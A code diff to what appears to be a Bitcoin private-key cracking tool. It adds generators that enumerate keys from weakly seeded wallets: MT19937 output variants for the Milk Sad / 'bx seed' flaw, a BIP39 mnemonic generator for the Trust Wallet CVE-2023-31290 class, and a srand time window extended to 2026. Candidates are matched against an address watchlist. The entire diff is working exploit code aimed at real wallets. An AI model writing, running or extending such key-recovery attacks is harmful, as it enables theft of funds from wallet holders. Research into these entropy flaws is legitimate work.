@@ -42,25 +42,53 @@ def _priv_from_bytes(b: bytes):
 
 # ---------------------------------------------------------------- mt19937 --
 
-def _mt_bytes(seed: int) -> bytes:
-    """std::mt19937(seed) first 32 output bytes.
+# ------------------------------------------------------- mt extraction -----
+# bx seed / Trust Wallet consumed MT19937 output differently across
+# implementations. These variants cover the plausible packings; each is a
+# separate slice of the same 2^32 seed space.
 
-    np.random.RandomState(scalar) seeds MT19937 via init_genrand -- bit-for-
-    bit identical to C++ std::mt19937(s). rk_fill emits genrand_int32
-    outputs little-endian, so bytes(32) = 8 uint32 LE words."""
+def _mt_variant_bytes(seed: int, nbytes: int, variant: int) -> bytes:
     import numpy as np
-    return np.random.RandomState(seed & 0xFFFFFFFF).bytes(32)
+    rs = np.random.RandomState(seed & 0xFFFFFFFF)
+    if variant == 0:
+        return rs.bytes(nbytes)                    # raw LE-word stream
+    if variant == 1:
+        return rs.bytes(nbytes)[::-1]              # reversed
+    if variant == 2:
+        return rs.bytes(nbytes * 2)[nbytes:]       # skip first block
+    if variant == 3:                                # byte-swap each word
+        b = rs.bytes(nbytes)
+        return b"".join(b[i:i + 4][::-1]
+                        for i in range(0, nbytes, 4))
+    if variant == 4:
+        return rs.bytes(nbytes * 3)[2 * nbytes:]   # skip two blocks
+    raise ValueError(variant)
+
+
+MT_VARIANTS = 5
+
+
+def _mt_bytes(seed: int) -> bytes:
+    """std::mt19937(seed) first 32 output bytes (variant 0, kept for tests)."""
+    return _mt_variant_bytes(seed, 32, 0)
 
 
 class Mt32Gen:
-    """index == 32-bit PRNG seed (Milk Sad class)."""
+    """index -> (32-bit seed, extraction variant) -> privkey.
+
+    Covers the Milk Sad / libbitcoin `bx seed` flaw class: wallets whose
+    entropy came from MT19937 seeded with a 32-bit value. Space =
+    2^32 seeds x MT_VARIANTS output packings."""
     kind = "mt32"
 
     def space(self):
-        return 1 << 32
+        return (1 << 32) * MT_VARIANTS
 
     def candidate(self, i):
-        return _priv_from_bytes(_mt_bytes(i))
+        i = int(i)
+        v = i % MT_VARIANTS
+        seed = i // MT_VARIANTS
+        return _priv_from_bytes(_mt_variant_bytes(seed, 32, v))
 
 
 # ---------------------------------------------------------------- srand ---
@@ -113,7 +141,8 @@ class SrandGen:
     the brainwallet / early-mobile-wallet era)."""
     kind = "srand"
     T0 = 1230768000    # 2009-01-01
-    T1 = 1451606400    # 2016-01-01
+    T1 = 1767225600    # 2026-01-01 (extended: legacy scripts/bots kept
+                       # using srand(time) well past 2016)
     NLCG = len(_LCGS)
     NEXTR = len(_EXTRACTS)
 
@@ -263,6 +292,37 @@ class PassphraseGen:
         return None
 
 
+# ------------------------------------------------------------- bip39-mt ----
+
+class Bip39MtGen:
+    """Trust Wallet / CVE-2023-31290 class: 32-bit MT19937 seed ->
+    128-bit entropy -> 12-word BIP39 mnemonic -> BIP32 path -> privkey.
+
+    index -> (seed, extraction variant, derivation path). Two paths seen
+    on-chain for BTC: m/44'/0'/0'/0/0 (legacy P2PKH) and m/84'/0'/0'/0/0
+    (native segwit -- same compressed-pubkey hash160 our watchlist
+    matches). Space = 2^32 x MT_VARIANTS x 2 paths."""
+    kind = "bip39mt"
+    ENT = 16                      # 128-bit entropy -> 12 words
+    PATHS = ("m/44'/0'/0'/0/0", "m/84'/0'/0'/0/0")
+
+    def space(self):
+        return (1 << 32) * MT_VARIANTS * len(self.PATHS)
+
+    def candidate(self, i):
+        from .bip39 import (derive_path, mnemonic_from_entropy,
+                            seed_from_mnemonic)
+        i = int(i)
+        per_seed = MT_VARIANTS * len(self.PATHS)
+        rem = i % per_seed
+        v = rem % MT_VARIANTS
+        pi = rem // MT_VARIANTS
+        seed = i // per_seed
+        ent = _mt_variant_bytes(seed, self.ENT, v)
+        mn = mnemonic_from_entropy(ent)
+        return derive_path(seed_from_mnemonic(mn), self.PATHS[pi])
+
+
 # ------------------------------------------------------------- registry ----
 
 def build_generator(spec: dict):
@@ -281,8 +341,10 @@ def build_generator(spec: dict):
         return HexPatGen()
     if kind == "pass":
         return PassphraseGen(spec["wordlist"])
+    if kind == "bip39mt":
+        return Bip39MtGen()
     raise ValueError(f"unknown pattern kind {kind!r}")
 
 
 # Default pattern -> source-name suffix used in sources.json / --source.
-DEFAULT_PATTERN_KINDS = ("mt32", "srand", "hex")
+DEFAULT_PATTERN_KINDS = ("mt32", "srand", "hex", "bip39mt")
